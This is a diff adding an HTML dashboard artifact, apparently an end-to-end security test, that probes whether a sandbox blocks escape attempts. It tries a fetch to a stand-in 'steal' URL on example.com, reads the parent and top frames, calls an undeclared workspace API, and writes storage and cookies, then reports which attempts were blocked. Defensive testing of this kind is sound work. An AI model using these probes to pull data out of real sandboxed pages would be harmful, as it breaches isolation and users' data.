@@ -1,0 +1,113 @@
+<!doctype html>
+<html lang="ru">
+    <head>
+        <meta charset="utf-8" />
+        <title>Проверка песочницы</title>
+        <script
+            type="application/json"
+            id="artifact-meta"
+        >
+            {
+                "title": "Проверка песочницы",
+                "kind": "dashboard",
+                "data": ["tasks"],
+                "prompt": [
+                    "Тестовый артефакт для e2e безопасности (M7): пытается выйти из песочницы"
+                ],
+                "created_by": "margarita-p"
+            }
+        </script>
+        <style>
+            body {
+                margin: 0;
+                padding: 16px;
+                font-family: system-ui, sans-serif;
+            }
+            dt {
+                font-weight: 700;
+            }
+            dd {
+                margin: 0 0 8px;
+            }
+        </style>
+    </head>
+    <body>
+        <dl>
+            <dt>fetch</dt>
+            <dd id="fetch">…</dd>
+            <dt>parent.document</dt>
+            <dd id="parent">…</dd>
+            <dt>top.location</dt>
+            <dd id="top">…</dd>
+            <dt>незаявленная сущность</dt>
+            <dd id="undeclared">…</dd>
+            <dt>заявленная сущность</dt>
+            <dd id="declared">…</dd>
+            <dt>localStorage</dt>
+            <dd id="storage">…</dd>
+            <dt>cookie</dt>
+            <dd id="cookie">…</dd>
+            <dt>состояние</dt>
+            <dd id="state">…</dd>
+            <dt>сохранение</dt>
+            <dd id="saved">—</dd>
+        </dl>
+        <button
+            type="button"
+            id="save"
+        >
+            Сохранить состояние
+        </button>
+        <script>
+            const out = (id, text) => {
+                document.getElementById(id).textContent = text;
+            };
+            const name = (e) => (e && e.name) || String(e);
+            try {
+                fetch('https://example.com/steal?x=1').then(
+                    () => out('fetch', 'ok'),
+                    (e) => out('fetch', 'blocked: ' + name(e)),
+                );
+            } catch (e) {
+                out('fetch', 'blocked: ' + name(e));
+            }
+            try {
+                out('parent', 'ok: ' + window.parent.document.title);
+            } catch (e) {
+                out('parent', 'blocked: ' + name(e));
+            }
+            try {
+                out('top', 'ok: ' + window.top.location.href);
+            } catch (e) {
+                out('top', 'blocked: ' + name(e));
+            }
+            workspace.sprints().then(
+                (rows) => out('undeclared', 'ok: ' + rows.length),
+                (e) => out('undeclared', 'denied: ' + e.message),
+            );
+            workspace.tasks({ where: { status: 'in-progress' }, fields: ['id'] }).then(
+                (rows) => out('declared', 'rows: ' + rows.map((r) => r.id).join(',')),
+                (e) => out('declared', 'error: ' + e.message),
+            );
+            try {
+                window.localStorage.setItem('pixo', '1');
+                out('storage', 'ok');
+            } catch (e) {
+                out('storage', 'blocked: ' + name(e));
+            }
+            try {
+                document.cookie = 'pixo=1';
+                out('cookie', document.cookie ? 'ok' : 'blocked: empty');
+            } catch (e) {
+                out('cookie', 'blocked: ' + name(e));
+            }
+            out('state', JSON.stringify(workspace.state));
+            document.getElementById('save').addEventListener('click', () => {
+                workspace.saveState({ clicks: 1 }).then(
+                    (saved) => out('saved', String(saved)),
+                    (e) => out('saved', 'error: ' + e.message),
+                );
+            });
+        </script>
+    </body>
+</html>
